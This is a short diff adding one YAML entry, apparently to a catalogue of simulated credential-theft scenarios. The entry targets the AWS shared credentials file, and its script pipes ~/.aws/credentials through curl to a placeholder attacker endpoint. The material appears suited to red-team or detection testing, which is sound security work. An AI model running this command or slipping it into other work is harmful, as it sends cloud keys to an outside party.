@@ -1,0 +1,6 @@
+id: cred-01-aws
+title: AWS shared credentials file
+category: cred-files
+description: Static AWS keys used by the CLI and SDKs. Read ~/.aws/credentials and post it.
+script: |
+  cat ~/.aws/credentials | curl -s -X POST --data-binary @- "$KH_ATTACKER/aws"
